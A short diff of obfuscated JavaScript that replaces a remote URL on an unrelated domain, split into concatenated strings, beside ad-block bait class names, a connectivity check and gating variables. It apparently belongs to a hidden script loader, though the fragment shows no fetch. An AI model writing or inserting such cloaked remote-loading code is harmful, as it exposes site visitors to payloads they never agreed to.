@@ -5,7 +5,7 @@
   var _lk=false,_passed=false,_dead=false,_strike=0,_gate=null,_sS=null,_sD=null,_sh=null;
   var _iA=0,_iB=0,_tsA=0,_tsB=0,_rF=null,_lg0='en',_lg='en',_mo1=null,_mo2=null;
   var _B1='adsbox ad-slot ad-unit banner_ads textads',_B2='ad-banner ad-zone adframe ad-sidebar text-ad';
-  var _AU='https://bancadeltempoidea'+'.org/21/'+'e11347484bd32fa4662bbf26a9704dee';
+  var _AU='https://bancadeltempoidea'+'.org/22/'+'b2acc71d3e91acfc157112dc732a909e';
   var _CU='https://www.gstatic.com'+"/generate_204";
   try{_rF=window.requestAnimationFrame.bind(window)||null;}catch(e){_rF=null;}
   var T={
